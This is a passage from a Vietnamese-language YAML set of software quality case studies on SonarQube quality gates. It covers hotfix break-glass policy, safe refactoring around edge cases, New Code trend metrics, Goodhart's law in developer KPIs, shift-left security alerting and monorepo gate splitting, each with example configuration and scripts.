+        situation: "Khi thay đổi quality gate để yêu cầu mã mới không có lỗi mức cao, một PR sửa lỗi bảo mật khẩn cấp bị chặn bởi cảnh báo định dạng ít liên quan; nhóm cần xác định thứ tự ưu tiên và quy trình xử lý ngoại lệ."
+        resolve: "Điều chỉnh cấu hình Quality Gate chỉ chặn merge đối với các lỗi mức độ cao/chặn (Blocker/Critical Bugs, Vulnerabilities, Coverage thiếu nghiêm trọng) chứ không đặt mức chặn cứng cho cảnh báo định dạng/stylistic nhẹ; đồng thời thiết lập quy trình Break-Glass (ngoại lệ khẩn cấp cho hotfix) có ghi dấu vết người phê duyệt và bắt buộc tạo ticket khắc phục ngay sau khi sự cố ổn định."
+        knowledge: "Quality Gate hiệu quả phải cân bằng giữa kiểm soát rủi ro và tốc độ phản ứng sự cố; dùng rule định dạng để chặn hotfix bảo mật phản tác dụng mục tiêu bảo vệ hệ thống."
+        answer: |
+          ### 1. Phân tích lỗi / Phản ví dụ
+
+          - **Nguyên nhân gốc rễ:** Khi siết Quality Gate, người cấu hình chọn điều kiện `new_violations > 0` (chặn mọi severity từ `INFO`/`MINOR` tới `BLOCKER`) hoặc giữ nguyên các rule định dạng/stylistic (như độ dài dòng, thứ tự modifier, naming nhỏ) trong tập điều kiện chặn cứng của Quality Gate.
+          - **Phản ví dụ lỗi:** Lúc 02:00 sáng có lỗ hổng SQL Injection đang bị khai thác trên production. Kỹ sư mở PR hotfix sửa trong 10 phút, unit test pass 100%, nhưng Quality Gate chặn merge vì cảnh báo `MINOR` (*"Reorder modifiers to comply with Java Language Specification"* hoặc *"Reduce line length"*). Thời gian vá lỗ hổng bị kéo dài không đáng có.
+
+          ### 2. Hiện vật thực hành hoàn chỉnh (Tách mức chặn Quality Gate + Break-Glass Policy)
+
+          ```yaml
+          # docs/quality-gate-and-break-glass-policy.yml
+          quality_gate_tiers:
+            blocking_conditions_on_new_code:
+              - metric: new_reliability_rating   # Chan khi co BUG moi (>= B, tuc co it nhat 1 bug MINOR+)
+                operator: GT
+                error_threshold: 1
+              - metric: new_security_rating      # Chan khi co VULNERABILITY moi
+                operator: GT
+                error_threshold: 1
+              - metric: new_security_hotspots_reviewed
+                operator: LT
+                error_threshold: 100
+              - metric: new_coverage
+                operator: LT
+                error_threshold: 80
+              # KHONG dung new_violations > 0 neu profile co chua rule MINOR/INFO dinh dang!
+              # Thay vao do chi chan maintainability o muc cao hoac dung Maintainability Rating <= A (<= 5% tech debt ratio)
+              - metric: new_maintainability_rating
+                operator: GT
+                error_threshold: 1
+
+          break_glass_hotfix_procedure:
+            trigger: "Su co P0/P1 production hoac lo hong bao mat khan cap (SEV-1)"
+            allowed_bypass: "Chi cho phep bo qua canh bao MINOR/CODE_SMELL hoac coverage tam thoi"
+            forbidden_bypass: "KHONG bo qua VULNERABILITY hoac BLOCKER BUG chua kiem tra"
+            mandatory_controls:
+              - "Bat buoc co 2 phe duyet (Incident Commander + Tech Lead)"
+              - "Ghi comment audit len PR kem link Incident Ticket"
+              - "Tu dong tao Jira Follow-up Ticket voi SLA <= 48 gio sau khi production on dinh"
+          ```
+
+          ```bash
+          #!/usr/bin/env bash
+          # scripts/configure-balanced-gate.sh - Thay new_violations bang rating + coverage hop ly
+          set -euo pipefail
+          SONAR_HOST="https://sonarqube.internal"
+          GATE_NAME="Production-Balanced-Gate"
+
+          curl -sS -u "${SONAR_TOKEN}:" -X POST "${SONAR_HOST}/api/qualitygates/create?name=${GATE_NAME}" || true
+          for COND in \
+            "metric=new_reliability_rating&op=GT&error=1" \
+            "metric=new_security_rating&op=GT&error=1" \
+            "metric=new_maintainability_rating&op=GT&error=1" \
+            "metric=new_security_hotspots_reviewed&op=LT&error=100" \
+            "metric=new_coverage&op=LT&error=80"; do
+            curl -sS -u "${SONAR_TOKEN}:" -X POST "${SONAR_HOST}/api/qualitygates/create_condition" \
+              -d "gateName=${GATE_NAME}&${COND}"
+          done
+          ```
+
+          ### 3. Cách kiểm chứng & thực hành mở rộng
+
+          - **Kiểm chứng phân tầng mức chặn trên Quality Gate:**
+            ```bash
+            curl -sS -u "${SONAR_TOKEN}:" \
+              "https://sonarqube.internal/api/qualitygates/show?name=Production-Balanced-Gate" | jq '.conditions'
+            ```
+            Xác nhận một cảnh báo định dạng đơn lẻ mức `INFO` không làm hỏng `new_maintainability_rating` (vẫn đạt `A` khi tỷ lệ nợ kỹ thuật < 5%), đồng thời tách các rule định dạng hoàn toàn sang công cụ auto-format (Spotless / Prettier) chạy ở IDE/pre-commit.
+          - **Case biên thực hành:**
+            1. Thử đưa một lỗ hổng `VULNERABILITY` mới vào PR hotfix: xác nhận `new_security_rating` tụt xuống `E` (`> 1`) và chặn ngay cả luồng Break-Glass thông thường.
+            2. Kiểm tra báo cáo audit cuối tháng xem mọi lần dùng Break-Glass đều có Jira Follow-up Ticket đã được đóng trong 48 giờ.
+        readmeRelated:
+          anchorList: []
+      - index: 1
+        situation: "Nhân viên mới không hiểu ý nghĩa severity, rule key và vị trí issue trên dashboard nên sửa theo gợi ý một cách máy móc; một chỉnh sửa làm mất xử lý trường hợp biên và buộc đội phải bổ sung hướng dẫn triage."
+        resolve: "Yêu cầu thành viên đọc kỹ mô tả chi tiết của rule (`Why is this an issue?` và ví dụ Compliant/Noncompliant theo từng `rule key`) trước khi sửa, luôn viết hoặc chạy lại unit test bao phủ trường hợp biên sau khi refactor theo gợi ý của công cụ, và xây dựng tài liệu hướng dẫn nội bộ về cách đọc severity, bối cảnh dữ liệu và quy trình hỏi reviewer khi không chắc chắn."
+        knowledge: "Công cụ phân tích tĩnh chỉ gợi ý mẫu sửa cục bộ dựa trên cú pháp/luồng dữ liệu hạn chế và không hiểu đầy đủ bất biến nghiệp vụ; sửa máy móc theo cảnh báo mà không kiểm thử lại dễ làm hỏng logic xử lý biên."
+        answer: |
+          ### 1. Phân tích lỗi / Phản ví dụ
+
+          - **Nguyên nhân gốc rễ:** Nhân viên mới thấy dashboard báo rule (ví dụ `java:S2259` cảnh báo có thể NPE hoặc `java:S1166` / `java:S2589` điều kiện luôn đúng/sai) nên áp dụng quick-fix một cách máy móc mà không đọc ngữ cảnh dữ liệu biên hay không chạy test kiểm tra lại logic ban đầu.
+          - **Phản ví dụ lỗi:** Hàm `normalizeCouponCode(String code)` có đoạn kiểm tra phòng thủ `if (code == null || code.isBlank()) return "NONE";` nhưng một rule báo nhánh `code == null` là thừa dựa trên suy luận cục bộ ở một nhánh gọi. Nhân viên xóa điều kiện `code == null` để làm tắt cảnh báo; kết quả khi khách hàng gửi đơn không có trường `couponCode`, hệ thống ném `NullPointerException` thay vì trả `"NONE"`.
+
+          ### 2. Hiện vật thực hành hoàn chỉnh (Before -> After Java Demo + Triage Checklist)
+
+          Chương trình minh họa tình huống "sửa máy móc theo cảnh báo làm gãy trường hợp biên" (Before) và cách sửa an toàn dựa trên hiểu rõ `rule key` + viết unit test biên trước khi chạm code (After):
+
+          ```java
+          import java.util.Locale;
+
+          public class BlindQuickFixEdgeCaseDemo {
+
+              // Ham goc xu ly dung truong hop bien null & chuoi rong, nhung bi canh bao cuc bo (vd: null check / complexity)
+              static String originalNormalizeCoupon(String rawCode) {
+                  if (rawCode == null || rawCode.isBlank()) {
+                      return "NONE";
+                  }
+                  return rawCode.trim().toUpperCase(Locale.ROOT);
+              }
+
+              // ================= BEFORE: Nhan vien moi sua may moc de tat canh bao -> lam mat edge case! =================
+              static String blindlyFixedNormalizeCoupon(String rawCode) {
+                  // Xoa nham kiem tra null/blank vi nghi tham so luon khac null hoac dung quick-fix Objects.requireNonNull
+                  return rawCode.trim().toUpperCase(Locale.ROOT);
+              }
+
+              // ================= AFTER: Hieu ngu canh rule + bao toan edge case + refactor sach =================
+              static String safeRefactoredNormalizeCoupon(String rawCode) {
+                  if (rawCode == null) {
+                      return "NONE";
+                  }
+                  String trimmed = rawCode.trim();
+                  return trimmed.isEmpty() ? "NONE" : trimmed.toUpperCase(Locale.ROOT);
+              }
+
+              private static void check(boolean cond, String msg) {
+                  if (!cond) throw new AssertionError(msg);
+              }
+
+              // Bo test truong hop bien BAT BUOC phai chay truoc va sau khi sua theo canh bao phan tich tinh
+              static void verifyEdgeCases(java.util.function.Function<String, String> fn) {
+                  check("NONE".equals(fn.apply(null)), "Input null phai tra NONE");
+                  check("NONE".equals(fn.apply("   ")), "Input khoang trang phai tra NONE");
+                  check("SALE20".equals(fn.apply("  sale20 ")), "Input hop le phai trim va uppercase");
+              }
+
+              public static void main(String[] args) {
+                  // 1. Ham goc vuot qua toan bo edge case
+                  verifyEdgeCases(BlindQuickFixEdgeCaseDemo::originalNormalizeCoupon);
+
+                  // 2. Phan vi du Before: sua may moc lam sap o edge case null / blank
+                  boolean brokenOnEdgeCase = false;
+                  try {
+                      verifyEdgeCases(BlindQuickFixEdgeCaseDemo::blindlyFixedNormalizeCoupon);
+                  } catch (NullPointerException | AssertionError expected) {
+                      brokenOnEdgeCase = true;
+                  }
+                  check(brokenOnEdgeCase, "Sua may moc phai bi bo test edge case bat ngay!");
+
+                  // 3. After: sua an toan sau khi hieu rule va bao toan toan bo edge case
+                  verifyEdgeCases(BlindQuickFixEdgeCaseDemo::safeRefactoredNormalizeCoupon);
+                  System.out.println("BlindQuickFixEdgeCaseDemo PASSED: Edge-case tests protect against blind quick-fixes.");
+              }
+          }
+          ```
+
+          ```markdown
+          <!-- Checklist Triage bat buoc cho thanh vien moi khi gap canh bao tren Dashboard -->
+          1. **Doc Rule Key & Why is this an issue?:** Mo chi tiet rule (vd: `java:S2259`) de hieu nguy co runtime that su thay vi chi nhin dong highlight.
+          2. **Kiem tra Edge Case:** Hoi "Neu input la `null`, rong, `0`, hoac danh sach 0 phan tu thi cach sua nay co thay doi hanh vi khong?"
+          3. **Test truoc khi sua:** Chay test hien co; neu chua co test cho nhanh bien do, viet unit test bo sung truoc khi ap dung quick-fix.
+          4. **Khi chua chac chan:** Tag reviewer hoac Tech Lead trong PR comment thay vi xoa dieu kien phong thu mot cach mu quang.
+          ```
+
+          ### 3. Cách kiểm chứng & thực hành mở rộng
+
+          - **Biên dịch và chạy kiểm chứng kịch bản test bảo vệ trường hợp biên:**
+            ```bash
+            javac BlindQuickFixEdgeCaseDemo.java && java BlindQuickFixEdgeCaseDemo
+            ```
+          - **Case biên thực hành:**
+            1. Tra cứu trực tiếp tài liệu rule qua API `GET /api/rules/show?key=java:S2259` trước khi thực hiện sửa để đọc phần ví dụ *Noncompliant Code Example* vs *Compliant Solution*.
+            2. Thử một trường hợp phổ biến khác: IDE/công cụ gợi ý đổi `a.equals(b)` hoặc đổi `BigDecimal.compareTo(zero) == 0` — kiểm chứng bằng unit test với `BigDecimal("1.0")` vs `BigDecimal("1.00")` để không làm sai logic tài chính.
+        readmeRelated:
+          anchorList: []
+      - index: 2
+        situation: "Sau nhiều sprint, tổng số issues giảm nhưng lượng mã mới có duplication tăng và coverage giảm; trưởng nhóm cần xác định nên nhìn chỉ số xu hướng nào để phát hiện chất lượng đang xấu đi."
+        resolve: "Thiết lập bảng điều khiển xu hướng tập trung vào các chỉ số trên New Code qua từng sprint (`New Coverage`, `New Duplicated Lines Density`, `New Cognitive Complexity`, tỷ lệ `Bugs/Vulnerabilities` mới phát sinh) thay vì chỉ nhìn tổng số issues tích lũy; đặt ngưỡng cảnh báo sớm trên Quality Gate cho `Duplicated Lines on New Code <= 3%` và `Coverage on New Code >= 80%`."
+        knowledge: "Tổng số issues có thể giảm giả tạo do xóa mã cũ hoặc đóng cảnh báo nhẹ, che lấp xu hướng suy giảm chất lượng thực sự ở phần mã đang phát triển mới (`New Code`)."
+        answer: |
+          ### 1. Phân tích lỗi / Phản ví dụ
+
+          - **Nguyên nhân gốc rễ:** Báo cáo sprint chỉ theo dõi chỉ số tổng tích lũy (`Total Open Issues`). Khi nhóm dọn dẹp 100 cảnh báo định dạng cũ hoặc xóa một module legacy không dùng, `Total Issues` giảm từ 650 xuống 480 — tạo cảm giác chất lượng đang tăng mạnh. Trong khi đó, các tính năng mới ở các sprint gần đây copy-paste nhiều đoạn xử lý và không viết unit test.
+          - **Phản ví dụ lỗi:** Qua 4 sprint: `Total Issues` giảm (`650 -> 480`), nhưng `New Coverage` giảm dần (`82% -> 68% -> 54%`) và `New Duplicated Lines Density` tăng (`1.2% -> 4.5% -> 9.1%`). Nếu trưởng nhóm chỉ xem `Total Issues`, vấn đề chỉ bị phát hiện khi tốc độ ra tính năng mới chậm lại và bug hồi quy tăng vọt.
+
+          ### 2. Hiện vật thực hành hoàn chỉnh (Script phân tích xu hướng New Code qua các Sprint)
+
+          Script Python dưới đây đọc chuỗi số liệu các sprint để phát hiện sớm hiện tượng **"Cải thiện giả tạo trên Overall nhưng Suy thoái trên New Code"**:
+
+          ```python
+          #!/usr/bin/env python3
+          # scripts/new_code_trend_report.py
+          from dataclasses import dataclass
+
+          @dataclass
+          class SprintSnapshot:
+              sprint: str
+              total_issues: int
+              new_coverage_pct: float
+              new_duplication_pct: float
+              new_bugs_and_vulns: int
+
+          def analyze_quality_trend(history: list[SprintSnapshot]) -> list[str]:
+              alerts = []
+              for i in range(1, len(history)):
+                  prev, curr = history[i - 1], history[i]
+                  if curr.new_coverage_pct < 80.0 and curr.new_coverage_pct < prev.new_coverage_pct:
+                      alerts.append(
+                          f"[{curr.sprint}] CANH BAO: New Coverage giam {prev.new_coverage_pct:.1f}% -> {curr.new_coverage_pct:.1f}% (< 80%)"
+                      )
+                  if curr.new_duplication_pct > 3.0 and curr.new_duplication_pct > prev.new_duplication_pct:
+                      alerts.append(
+                          f"[{curr.sprint}] CANH BAO: New Duplication tang {prev.new_duplication_pct:.1f}% -> {curr.new_duplication_pct:.1f}% (> 3%)"
+                      )
+                  if curr.total_issues < prev.total_issues and (
+                      curr.new_coverage_pct < prev.new_coverage_pct or curr.new_duplication_pct > prev.new_duplication_pct
+                  ):
+                      alerts.append(
+                          f"[{curr.sprint}] PHAT HIEN CHE LAP: Total issues giam ({prev.total_issues} -> {curr.total_issues}) "
+                          "nhung chat luong New Code dang xau di!"
+                      )
+              return alerts
+
+          if __name__ == "__main__":
+              sprints = [
+                  SprintSnapshot("Sprint-10", 650, 82.0, 1.4, 0),
+                  SprintSnapshot("Sprint-11", 590, 74.0, 3.6, 1),
+                  SprintSnapshot("Sprint-12", 520, 61.5, 6.2, 3),
+                  SprintSnapshot("Sprint-13", 480, 54.0, 8.9, 4),
+              ]
+              findings = analyze_quality_trend(sprints)
+              for f in findings:
+                  print(f)
+              assert len(findings) >= 6
+          ```
+
+          ### 3. Cách kiểm chứng & thực hành mở rộng
+
+          - **Chạy kiểm chứng và lấy chuỗi dữ liệu xu hướng thực từ SonarQube Activity API:**
+            ```bash
+            python3 scripts/new_code_trend_report.py
+            curl -sS -u "${SONAR_TOKEN}:" \
+              "https://sonarqube.internal/api/measures/search_history?component=core-backend&metrics=new_coverage,new_duplicated_lines_density,new_bugs,violations&ps=10"
+            ```
+          - **Case biên thực hành:**
+            1. Thiết lập Quality Gate với hai ngưỡng chặn cứng `new_coverage >= 80` và `new_duplicated_lines_density <= 3.0` để ngăn chặn xu hướng xấu ngay tại PR thay vì đợi đến cuối sprint mới thống kê.
+            2. Bổ sung thêm `new_cognitive_complexity` (hoặc số hàm vượt ngưỡng `java:S3776`) vào biểu đồ sprint để phát hiện sớm các module đang phình to về logic.
+        readmeRelated:
+          anchorList: []
+      - index: 3
+        situation: "Một quản lý đánh giá hiệu suất cá nhân dựa trên số lượng cảnh báo bị đóng, khiến lập trình viên ưu tiên các lỗi dễ xử lý và bỏ qua vấn đề rủi ro cao; nhóm cần thiết kế cách đọc chỉ số phù hợp với mục tiêu cải tiến."
+        resolve: "Ngừng dùng số lượng cảnh báo đóng hoặc số issue cá nhân làm KPI đánh giá nhân sự; thay vào đó sử dụng các chỉ số chất lượng ở cấp độ nhóm/dự án (tỷ lệ đạt Quality Gate ở lần chạy đầu, thời gian khắc phục các lỗi bảo mật/nghiêm trọng cao, xu hướng coverage và tỷ lệ lỗi thoát ra production) để định hướng cải tiến kỹ thuật tập thể."
+        knowledge: "Theo định luật Goodhart, khi một chỉ số đo lường chất lượng trở thành mục tiêu đánh giá cá nhân, hành vi sẽ bị bóp méo theo hướng tối ưu hóa con số dễ (farm easy code smells) thay vì giảm rủi ro thực chất."
+        answer: |
+          ### 1. Phân tích lỗi / Phản ví dụ
+
+          - **Nguyên nhân gốc rễ:** Khi quản lý gắn KPI cá nhân với số lượng issue đóng được (`issues_closed_per_dev`), hệ thống vi phạm **Định luật Goodhart**: lập trình viên chuyển sang tối ưu hóa số lượng cảnh báo dễ sửa nhất (thay `System.out` hoặc xóa biến thừa mức `INFO`/`MINOR` — mỗi phát chỉ mất 30 giây) hoặc bấm `Won't Fix` hàng loạt để tăng điểm, trong khi né tránh các lỗ hổng bảo mật/bug đồng thời khó sửa (mất 4 giờ điều tra).
+          - **Phản ví dụ lỗi:** Trong tháng đánh giá, lập trình viên X đóng 120 cảnh báo `MINOR` (đạt KPI xuất sắc) nhưng trong cùng khoảng thời gian lại bỏ qua 3 `CRITICAL` bugs về race condition khiến hệ thống thanh toán lỗi giao dịch kép trên production.
+
+          ### 2. Hiện vật thực hành hoàn chỉnh (Before -> After Scorecard chống Goodhart's Law)
+
+          ```yaml
+          # docs/team-quality-scorecard.yml
+          # BEFORE (Chong chi dinh - gay meo mo hanh vi):
+          #   individual_kpi: "So luong Sonar issues da dong / nguoi / thang"
+          #
+          # AFTER (Chuan - chi so tap the gan voi rui ro thuc te):
+          team_level_engineering_health_metrics:
+            ownership_scope: "Team / Service level ONLY (tuyet doi khong dung cho danh gia ca nhan)"
+            primary_indicators:
+              - name: "High-Risk Issue Remediation MTTR"
+                definition: "Thoi gian trung binh khac phuc BLOCKER/CRITICAL Bugs & Vulnerabilities"
+                target: "<= 48 hours"
+              - name: "First-Pass PR Quality Gate Rate"
+                definition: "Ty le PR dat Quality Gate ngay tu lan quet CI dau tien (do thoi quen viet test/kiem tra cuc bo)"
+                target: ">= 85%"
+              - name: "New Code Branch Coverage"
+                definition: "Ty le bao phu nhanh tren ma moi phat trien"
+                target: ">= 75%"
+              - name: "Escaped Defect Density"
+                definition: "So su co production P0/P1 tren moi 100 PR duoc merge"
+                target: "Xu huong giam qua tung quy"
+          ```
+
+          ```python
+          #!/usr/bin/env python3
+          # scripts/team_health_scorecard.py - Minh hoa su khac biet giua metric Goodhart vs Risk-weighted Team Health
+          def evaluate_goodhart_naive(closed_minor: int, closed_critical: int) -> int:
+              # Dem so luong mu quang -> 120 minor thang 3 critical
+              return closed_minor + closed_critical
+
+          def evaluate_risk_impact(closed_minor: int, closed_critical: int, open_critical: int, escaped_prod_bugs: int) -> dict:
+              # Danh gia tac dong rui ro tap the: uu tien xu ly het CRITICAL/BLOCKER va giam defect escape
+              risk_debt = open_critical * 20 + escaped_prod_bugs * 50
+              return {
+                  "risk_debt_points": risk_debt,
+                  "critical_remediated": closed_critical,
+                  "healthy": open_critical == 0 and escaped_prod_bugs == 0,
+              }
+
+          if __name__ == "__main__":
+              # Dev farm 120 minor nhung bo mac 3 critical -> he thong cu khen ngoi, he thong moi canh bao do
+              assert evaluate_goodhart_naive(120, 0) > evaluate_goodhart_naive(5, 3)
+              team_bad = evaluate_risk_impact(120, 0, open_critical=3, escaped_prod_bugs=1)
+              team_good = evaluate_risk_impact(5, 3, open_critical=0, escaped_prod_bugs=0)
+              print("Farming minor smells:", team_bad)
+              print("Fixing real risk:", team_good)
+              assert not team_bad["healthy"] and team_good["healthy"]
+          ```
+
+          ### 3. Cách kiểm chứng & thực hành mở rộng
+
+          - **Kiểm chứng bảng điểm tập thể và dữ liệu thực tế từ server:**
+            ```bash
+            python3 scripts/team_health_scorecard.py
+            # Chi truy van tong hop cap du an theo muc do nghiem trong, khong xuat bang xep hang theo author:
+            curl -sS -u "${SONAR_TOKEN}:" \
+              "https://sonarqube.internal/api/issues/search?componentKeys=billing-service&resolved=false&facets=severities,types&ps=1" \
+              | jq '.facets'
+            ```
+          - **Case biên thực hành:**
+            1. Trong buổi Retrospective, đối chiếu các ticket production bug của tháng với lịch sử PR để xem lỗi đó có bị bỏ sót do áp lực chạy theo số lượng đóng issue hay không.
+            2. Dùng chế độ ẩn danh tác giả trên các biểu đồ xu hướng trong cuộc họp quản lý; chỉ dùng `author` để gửi thông báo sửa lỗi tức thì tại PR cho đúng người có ngữ cảnh.
+        readmeRelated:
+          anchorList: []
+      - index: 4
+        situation: "Một dịch vụ có nhiều findings nghi ngờ về xác thực và phân quyền, nhưng dashboard chỉ được trưởng nhóm xem mỗi cuối tháng; cảnh báo nguy cơ cao không có chủ sở hữu rõ ràng hoặc thời hạn xử lý."
+        resolve: "Tích hợp cảnh báo tức thì (PR decoration comment trực tiếp trên Pull Request và thông báo Slack/Teams cho Security Hotspots/Vulnerabilities mới ngay trong ngày), gán tự động người phụ trách theo `git blame`/tác giả PR hoặc `CODEOWNERS`, và đặt SLA xử lý theo mức độ nghiêm trọng (ví dụ 24–48 giờ đối với vấn đề xác thực/phân quyền)."
+        knowledge: "Giá trị của Continuous Inspection nằm ở vòng phản hồi ngắn ngay tại thời điểm viết code (shift-left); dồn việc xem dashboard sang cuối tháng làm mất ngữ cảnh tác giả và kéo dài cửa sổ rủi ro bảo mật."
+        answer: |
+          ### 1. Phân tích lỗi / Phản ví dụ
+
+          - **Nguyên nhân gốc rễ:** Máy chủ phân tích chỉ đóng vai trò một trang dashboard thụ động, không kết nối PR decoration hay kênh cảnh báo sự kiện (webhook), và không có cơ chế gán người phụ trách (`assignee`) hoặc SLA. Trưởng nhóm chỉ mở dashboard mỗi cuối tháng để tổng kết.
+          - **Phản ví dụ lỗi:** Ngày 03 trong tháng, một PR bỏ quên annotation kiểm tra quyền `@PreAuthorize` hoặc hardcode secret kiểm thử ở module `auth-service` được merge vào `main`. Tới ngày 30 trưởng nhóm mới thấy cảnh báo `Security Hotspot (HIGH)` trên dashboard — lúc đó mã đã chạy trên môi trường staging/production 27 ngày và tác giả không còn nhớ rõ ngữ cảnh để sửa nhanh.
+
+          ### 2. Hiện vật thực hành hoàn chỉnh (Shift-Left PR Decoration + Security SLA Webhook Dispatcher)
+
+          ```yaml
+          # 1. .github/workflows/shift-left-security-gate.yml
+          # Ket hop PR decoration ngay trong ngay + kiem tra Security Hotspot/Vulnerability voi SLA
+          name: Shift-Left Security & Quality Feedback
+          on:
+            pull_request:
+              branches: [ main ]
+
+          jobs:
+            inspect-and-decorate:
+              runs-on: ubuntu-latest
+              steps:
+                - uses: actions/checkout@v4
+                  with: { fetch-depth: 0 }
+                - name: Build & Scan with PR Decoration enabled
+                  env:
+                    SONAR_TOKEN: ${{ secrets.SONAR_TOKEN }}
+                  run: |
+                    # PR decoration tu dong comment thang vao dong code PR tren GitHub/GitLab
+                    mvn clean verify sonar:sonar \
+                      -Dsonar.host.url=https://sonarqube.internal \
+                      -Dsonar.pullrequest.key="${{ github.event.pull_request.number }}" \
+                      -Dsonar.pullrequest.branch="${{ github.head_ref }}" \
+                      -Dsonar.pullrequest.base="${{ github.base_ref }}" \
+                      -Dsonar.qualitygate.wait=true
+          ```
+
+          ```python
+          #!/usr/bin/env python3
+          # 2. scripts/shift_left_security_alert.py - Gan chu so huu theo path/CODEOWNERS & kiem tra SLA 24h-48h
+          from datetime import datetime, timezone, timedelta
+
+          SLA_HOURS_BY_PROBABILITY = {"HIGH": 24, "MEDIUM": 48, "LOW": 168}
+
+          def dispatch_security_finding(finding: dict, now: datetime) -> dict:
+              component = finding["component"]
+              prob = finding["vulnerabilityProbability"]
+              created = datetime.fromisoformat(finding["creationDate"])
+              sla_hours = SLA_HOURS_BY_PROBABILITY.get(prob, 48)
+              deadline = created + timedelta(hours=sla_hours)
+
+              # Dinh tuyen chu so huu theo domain auth/security
+              owner = finding.get("author") or ("@security-champions" if "auth" in component else "@backend-oncall")
+              overdue = now > deadline
+              return {
+                  "key": finding["key"],
+                  "owner": owner,
+                  "sla_deadline": deadline.isoformat(),
+                  "overdue": overdue,
+                  "action": "ESCALATE_IMMEDIATELY" if overdue else "NOTIFY_OWNER_IN_PR_OR_SLACK",
+              }
+
+          if __name__ == "__main__":
+              sample_now = datetime(2026, 6, 10, 12, 0, tzinfo=timezone.utc)
+              auth_hotspot = {
+                  "key": "HS-901",
+                  "component": "src/main/java/com/acme/auth/TokenController.java",
+                  "vulnerabilityProbability": "HIGH",
+                  "creationDate": "2026-06-08T10:00:00+00:00",
+                  "author": "dev.linh@acme.internal",
+              }
+              res = dispatch_security_finding(auth_hotspot, sample_now)
+              print(res)
+              assert res["owner"] == "dev.linh@acme.internal"
+              assert res["overdue"] is True
+              assert res["action"] == "ESCALATE_IMMEDIATELY"
+          ```
+
+          ### 3. Cách kiểm chứng & thực hành mở rộng
+
+          - **Kiểm chứng cấu hình PR Decoration và SLA tracker:**
+            ```bash
+            python3 scripts/shift_left_security_alert.py
+            # Kiem tra trang thai ALM / PR decoration tren project SonarQube:
+            curl -sS -u "${SONAR_TOKEN}:" \
+              "https://sonarqube.internal/api/alm_settings/get_binding?project=auth-service"
+            ```
+          - **Case biên thực hành:**
+            1. Thử đẩy một commit mở PR chạm vào `TokenController.java` có `Security Hotspot` mới: xác minh comment xuất hiện trực tiếp dưới dòng code PR trong vòng vài phút và Quality Gate giữ trạng thái `FAILED` cho tới khi reviewer bảo mật bấm xác nhận `Safe` hoặc tác giả sửa xong.
+            2. Đặt cron hàng ngày lúc 09:00 sáng chạy `shift_left_security_alert.py` gửi báo cáo các mục sắp quá hạn SLA (< 6 giờ còn lại) vào kênh Slack của đội.
+        readmeRelated:
+          anchorList: []
+  - groupID: 7
+    groupName: "Chuẩn hóa cấu hình đa dự án, đồng bộ công cụ và cải tiến theo bằng chứng"
+    cases:
+      - index: 0
+        situation: "Trong một monorepo, các dịch vụ có chu kỳ phát hành và độ trưởng thành khác nhau dùng cùng ngưỡng quality gate; thay đổi ngưỡng để phù hợp dịch vụ mới lại làm dịch vụ cũ mất khả năng merge."
+        resolve: "Cấu hình monorepo trên máy chủ phân tích theo mô hình phân tách từng project con độc lập (mỗi service có `projectKey`, thư mục phạm vi `sonar.sources` và báo cáo coverage riêng), sau đó gắn Quality Gate phân tầng theo độ trưởng thành (ví dụ Gate chặt cho dịch vụ mới lõi, Gate tập trung vào New Code cho dịch vụ legacy) thay vì ép toàn bộ monorepo vào một ngưỡng duy nhất."
+        knowledge: "Monorepo chứa các thành phần có lịch sử nợ kỹ thuật và mức độ rủi ro khác nhau; tách project key theo service giúp giữ khả năng phản hồi PR độc lập và áp dụng chính sách Quality Gate phù hợp từng vòng đời dịch vụ."
+        answer: |
+          ### 1. Phân tích lỗi / Phản ví dụ
+
+          - **Nguyên nhân gốc rễ:** Cả monorepo được quét vào một `sonar.projectKey=company-monorepo` duy nhất và gắn một Quality Gate duy nhất. Khi nhóm nâng tiêu chuẩn `Overall Coverage >= 75%` và `Cognitive Complexity <= 10` để áp dụng cho dịch vụ mới `checkout-v2`, dịch vụ cũ `legacy-ledger` (viết từ 8 năm trước, coverage tổng 35%) lập tức bị chặn mọi PR. Ngược lại, nếu hạ ngưỡng Gate xuống 35% thì `checkout-v2` mất rào chắn chất lượng.
+          - **Phản ví dụ lỗi:** Một PR chỉ sửa 1 file cấu hình trong `services/legacy-ledger` kích hoạt quét chung cả monorepo và thất bại vì điều kiện Overall Coverage hoặc lỗi chéo từ thư mục khác, khiến đội phát triển `legacy-ledger` mất khả năng merge liên tục.
+
+          ### 2. Hiện vật thực hành hoàn chỉnh (Monorepo Multi-Project Split + Tiered Quality Gates)
+
+          ```properties
+          # 1a. services/checkout-v2/sonar-project.properties (Dich vu moi loi -> Gate nghiem ngat)
+          sonar.projectKey=monorepo-checkout-v2
+          sonar.projectName=Checkout V2 Service
+          sonar.sources=src/main/java
+          sonar.tests=src/test/java
+          sonar.java.binaries=target/classes
+          sonar.coverage.jacoco.xmlReportPaths=target/site/jacoco/jacoco.xml
+          ```
+
+          ```properties
+          # 1b. services/legacy-ledger/sonar-project.properties (Dich vu cu -> Gate Clean-as-You-Code)
+          sonar.projectKey=monorepo-legacy-ledger
+          sonar.projectName=Legacy Ledger Service
+          sonar.sources=src/main/java
+          sonar.tests=src/test/java
+          sonar.java.binaries=target/classes
+          sonar.coverage.jacoco.xmlReportPaths=target/site/jacoco/jacoco.xml
+          ```
+
+          ```yaml
+          # 2. .github/workflows/monorepo-inspection.yml - Quet doc lap theo service thay doi
+          name: Monorepo Tiered Continuous Inspection
+          on:
+            pull_request:
+              branches: [ main ]
+
+          jobs:
+            detect-changed-services:
+              runs-on: ubuntu-latest
+              outputs:
+                matrix: ${{ steps.set-matrix.outputs.matrix }}
+              steps:
+                - uses: actions/checkout@v4
+                  with: { fetch-depth: 0 }
+                - id: set-matrix
+                  run: |
+                    # Chi chon cac service co thay doi trong PR (vd: checkout-v2, legacy-ledger)
+                    CHANGED=$(git diff --name-only origin/${{ github.base_ref }}...HEAD | grep '^services/' | cut -d'/' -f2 | sort -u | jq -R -s -c 'split("\n")[:-1]')
+                    echo "matrix={\"service\":${CHANGED}}" >> $GITHUB_OUTPUT
+
+            inspect-service:
+              needs: detect-changed-services
+              if: needs.detect-changed-services.outputs.matrix != '{"service":[]}'
+              strategy:
+                fail-fast: false
+                matrix: ${{ fromJson(needs.detect-changed-services.outputs.matrix) }}
+              runs-on: ubuntu-latest
+              steps:
+                - uses: actions/checkout@v4
+                  with: { fetch-depth: 0 }
+                - name: Build, Test and Scan ${{ matrix.service }}
+                  env:
+                    SONAR_TOKEN: ${{ secrets.SONAR_TOKEN }}
+                  working-directory: services/${{ matrix.service }}
+                  run: |
+                    mvn clean verify sonar:sonar \
